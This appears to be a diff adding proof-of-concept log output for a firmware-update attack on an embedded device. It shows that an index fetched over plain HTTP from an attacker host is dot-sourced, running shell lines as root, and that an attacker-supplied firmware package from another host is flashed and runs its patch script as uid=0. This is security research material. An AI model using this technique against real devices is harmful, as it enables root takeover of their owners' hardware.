@@ -1,0 +1,31 @@
+[poc] index URL: http://10.0.2.100/poc_index.txt
+### [4] /etc/init.d/auto_check_new_fw $URL 0 <isp-id> <version>: wget fetches the index over plain HTTP, then dot-sources it
+Connecting to 10.0.2.100 (10.0.2.100:80)
+
+firmware_auto_downlo   0% |                               |     0  --:--:-- ETA
+firmware_auto_downlo 100% |*******************************|   297  --:--:-- ETA
+[PAYLOAD] shell lines inside the index fetched over HTTP executed: uid=0
+[poc] auto_check_new_fw exit=0
+[poc] downloaded index (first lines): HREF='http://10.0.2.101:8080/'|A1_FW_VER='V6.99.99'|A1_FW_URL='poc_fw.upg'|A1_FW_LOG='none'|
+[poc] /tmp/check_new_fw_result:
+STATUS='OK'
+NEW_FIRMWARE_COUNT='1'
+HREF='http://10.0.2.101:8080/'
+FIRMWARE_INFO_1='ENCODER,V6.99.99,poc_fw.upg,none'
+[poc] marker written by shell lines inside the fetched index: owned
+### [5] /etc/init.d/fw_auto_upgrade ENCODER: wget $HREF$FWLINK -> /etc/init.d/firmware save 1 /tmp/new_fw.bin 0
+Connecting to 10.0.2.101:8080 (10.0.2.101:8080)
+
+new_fw.bin             0% |                               |     0  --:--:-- ETA
+new_fw.bin           100% |*******************************|   458  --:--:-- ETA
+Erase mtd_bootp2
+[STUB flash_eraseall] /dev/mtd_bootp2
+Write firmware image ...
+[STUB nandwrite] dev=/dev/mtd_bootp2 source=stdin bytes=101 sha256=1f692861eabc0b0678681797d21f641f8828723f04a6e0d885e70d6b09487074
+tar: mtd_uboot.bin: not found in archive
+[STUB fw_setenv] change_partition 1
+[PAYLOAD] fw_upg_patch.sh from the attacker package is executing: uid=0 euid=0
+[PAYLOAD] started by parent pid 774: /bin/sh /etc/init.d/firmware save 1 /tmp/new_fw.bin 0 
+[poc] fw_auto_upgrade exit=0  Fail=  fw_status=  payload-marker=owned
+[poc] downloaded image was moved by the updater (firmware:46):   root           458 Mar 31 00:00 /tmp/download.tgz
+### PHASE2-END
